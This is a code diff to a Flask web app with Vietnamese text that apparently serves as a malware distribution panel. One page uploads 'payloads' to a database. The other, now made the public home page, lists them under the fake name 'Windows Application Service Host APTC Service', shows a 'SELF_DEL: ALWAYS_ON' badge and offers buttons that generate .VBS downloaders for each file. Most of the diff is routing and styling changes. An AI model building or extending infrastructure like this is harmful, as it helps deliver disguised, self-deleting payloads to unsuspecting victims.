@@ -491,29 +491,6 @@ DANGER_THEME_CSS = r"""
         border: 1px solid rgba(255, 42, 85, 0.55);
     }
 
-    .footer-links {
-        margin-top: 16px;
-        padding-top: 12px;
-        border-top: 1px solid var(--border-dim);
-        font-family: 'Cascadia Code', 'Consolas', monospace;
-        font-size: 0.84em;
-        display: flex;
-        justify-content: space-between;
-        gap: 10px;
-        flex-wrap: wrap;
-    }
-
-    .footer-links a {
-        color: var(--cyan);
-        text-decoration: none;
-        font-weight: 700;
-    }
-
-    .footer-links a:hover {
-        color: var(--crimson);
-        text-decoration: underline;
-    }
-
     .hint {
         margin-top: 12px;
         padding: 10px 12px;
@@ -528,28 +505,6 @@ DANGER_THEME_CSS = r"""
     .hint b {
         color: var(--text-main);
         font-family: 'Cascadia Code', 'Consolas', monospace;
-    }
-
-    .top-bar {
-        margin-bottom: 16px;
-        font-family: 'Cascadia Code', 'Consolas', monospace;
-        font-size: 0.86em;
-        display: flex;
-        justify-content: space-between;
-        align-items: center;
-        gap: 12px;
-        flex-wrap: wrap;
-    }
-
-    .top-bar a {
-        color: var(--cyan);
-        text-decoration: none;
-        font-weight: 700;
-    }
-
-    .top-bar a:hover {
-        color: var(--crimson);
-        text-decoration: underline;
     }
 
     #file-list {
@@ -675,10 +630,6 @@ UPLOAD_PAGE_HTML = """
 
         <button id="submitBtn" class="btn btn-primary" type="button">Push Payload lên DB</button>
         <div id="statusBox" class="status"></div>
-
-        <div class="footer-links">
-            <a href="/uploaded">Mở danh sách payload đã nạp →</a>
-        </div>
     </div>
 
     <div class="box">
@@ -835,7 +786,7 @@ UPLOAD_PAGE_HTML = """
 """
 
 
-UPLOADED_PAGE_HTML = """
+PUBLIC_HOME_HTML = """
 <!DOCTYPE html>
 <html lang="vi">
 <head>
@@ -854,9 +805,9 @@ UPLOADED_PAGE_HTML = """
     <div class="box">
         <div class="sys-tag"><span class="pulse-dot"></span>REPO // ACTIVE_BINARIES</div>
         <h2>Windows Application Service Host APTC Service</h2>
-        <div class="top-bar">
-            <a href="/">← Quay lại bảng điều khiển Upload</a>
+        <div class="badge-row">
             <span class="badge">TOKEN: <strong>windows</strong></span>
+            <span class="badge">SELF_DEL: <strong>ALWAYS_ON</strong></span>
         </div>
 
         <div id="file-list"></div>
@@ -877,7 +828,7 @@ UPLOADED_PAGE_HTML = """
 
     async function refreshFilesFromApi() {
         try {
-            const res = await fetch('/uploaded/api/files', { cache: 'no-store' });
+            const res = await fetch('/api/files', { cache: 'no-store' });
             if (res.ok) {
                 const files = await res.json();
                 renderFiles(files);
@@ -907,7 +858,7 @@ UPLOADED_PAGE_HTML = """
     function triggerVbsForId(fileId) {
         const file = latestFiles.find(f => Number(f.id) === Number(fileId));
         if (!file) return;
-        const downloadUrl = `${window.location.origin}/uploaded/download/${file.id}`;
+        const downloadUrl = `${window.location.origin}/download/${file.id}`;
         downloadVbsFile(FIXED_TOKEN, file.filename, downloadUrl);
     }
 
@@ -928,7 +879,7 @@ UPLOADED_PAGE_HTML = """
                 </div>
                 <div class="actions">
                     <button type="button" class="btn-vbs" onclick="triggerVbsForId(${Number(file.id)})">Tải .VBS</button>
-                    <a href="/uploaded/download/${file.id}" class="btn-download">Tải nguyên file</a>
+                    <a href="/download/${file.id}" class="btn-download">Tải nguyên file</a>
                 </div>
             `;
             fileListDiv.appendChild(card);
@@ -951,8 +902,14 @@ UPLOADED_PAGE_HTML = """
 """
 
 
-@app.route('/', methods=['GET', 'POST'])
-def index_upload():
+@app.route('/', methods=['GET'])
+def index_home():
+    return render_template_string(PUBLIC_HOME_HTML)
+
+
+@app.route('/upload/', methods=['GET', 'POST'])
+@app.route('/upload', methods=['GET', 'POST'])
+def upload_page():
     if request.method == 'GET':
         return render_template_string(UPLOAD_PAGE_HTML)
 
@@ -983,7 +940,7 @@ def index_upload():
 @app.route('/uploaded/')
 @app.route('/uploaded')
 def uploaded_list_page():
-    return render_template_string(UPLOADED_PAGE_HTML)
+    return render_template_string(PUBLIC_HOME_HTML)
 
 
 @app.route('/uploaded/api/files')
